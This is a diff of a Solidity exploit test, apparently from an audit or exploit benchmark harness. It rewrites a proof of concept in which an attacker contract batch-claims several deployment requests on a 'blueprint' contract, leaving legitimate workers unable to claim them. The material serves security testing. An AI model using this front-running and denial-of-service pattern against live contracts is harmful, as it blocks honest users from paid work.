@@ -2,70 +2,62 @@
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
+interface ISubmitDeployment_108_L08_r1 {
+    function submitDeploymentRequest(bytes32 projectId, bytes32 requestID) external returns (bool);
+}
+
+contract BatchClaimer_108_L08_r1 {
+    function claim(address bp, bytes32[] calldata pids, bytes32[] calldata rids) external {
+        for (uint256 i = 0; i < pids.length; i++) {
+            ISubmitDeployment_108_L08_r1(bp).submitDeploymentRequest(pids[i], rids[i]);
+        }
+    }
+}
+
 contract Exploit_108_L08_r1 is ExhibitHarness {
-    address internal attacker = address(0xA77AC);
-    address internal legitWorker = address(0x1E617);
-    address internal user = address(0xB0B);
-
-    function _setup() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 10e18);
-        mockToken.mint(user, 1000e18);
-        vm.prank(user);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createPaidRequest(bytes32 pid) private returns (bytes32 reqId) {
-        vm.prank(user);
-        reqId = blueprint.createAgentWithToken(pid, "proposal", address(0), "https://srv", address(mockToken));
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
-        _attacker(attacker);
-        _setup();
 
-        // Probe before: legit worker claims request A (must succeed)
-        bytes32 reqA = _createPaidRequest(bytes32(uint256(1)));
+        bytes32 pA = bytes32(uint256(1));
+        bytes32 pB = bytes32(uint256(2));
+        bytes32 pC = bytes32(uint256(3));
+
+        bytes32 rA = blueprint.createProjectIDAndDeploymentRequest(pA, "proposalA", "https://server");
+        bytes32 rB = blueprint.createProjectIDAndDeploymentRequest(pB, "proposalB", "https://server");
+        bytes32 rC = blueprint.createProjectIDAndDeploymentRequest(pC, "proposalC", "https://server");
+
+        address legitWorker = address(0xBEEF);
+
+        // Probe before: legitimate worker claims request A successfully.
         vm.prank(legitWorker);
         bool okBefore = _probe(
-            "claim",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, bytes32(uint256(1)), reqA)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pA, rA)
         );
         assertTrue(okBefore, "legit claim before should succeed");
 
-        // Attack: attacker claims request B and never submits proof
-        bytes32 reqB = _createPaidRequest(bytes32(uint256(2)));
-        vm.prank(attacker);
-        blueprint.submitDeploymentRequest(bytes32(uint256(2)), reqB);
+        // Attacker contract atomically claims requests B and C in one transaction.
+        BatchClaimer_108_L08_r1 attacker = new BatchClaimer_108_L08_r1();
+        address attackerAddr = address(attacker);
+        _attacker(attackerAddr);
 
-        // Attacker tries to look active / unstick via config update (must revert: not deployment owner)
-        vm.prank(attacker);
-        (bool cfgOk,) = address(blueprint).call(
-            abi.encodeWithSelector(
-                blueprint.updateWorkerDeploymentConfig.selector,
-                address(mockToken),
-                bytes32(uint256(2)),
-                reqB,
-                "cfg"
-            )
-        );
-        assertFalse(cfgOk, "attacker worker cannot update config");
+        bytes32[] memory pids = new bytes32[](2);
+        bytes32[] memory rids = new bytes32[](2);
+        pids[0] = pB;
+        rids[0] = rB;
+        pids[1] = pC;
+        rids[1] = rC;
+        attacker.claim(address(blueprint), pids, rids);
 
-        // Attacker registers a public key (permissionless) but still never submits proof
-        vm.prank(attacker);
-        blueprint.setWorkerPublicKey(hex"1234");
-
-        // Probe after: legit worker tries to claim the attacker-claimed request B -> reverts (stuck)
+        // Probe after: legitimate worker cannot claim fresh request B anymore.
         vm.prank(legitWorker);
         bool okAfter = _probe(
-            "claim",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, bytes32(uint256(2)), reqB)
+            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pB, rB)
         );
-        assertFalse(okAfter, "legit claim after should revert (DoS)");
+        assertFalse(okAfter, "legit claim after should revert due to attacker batch claim");
     }
 }
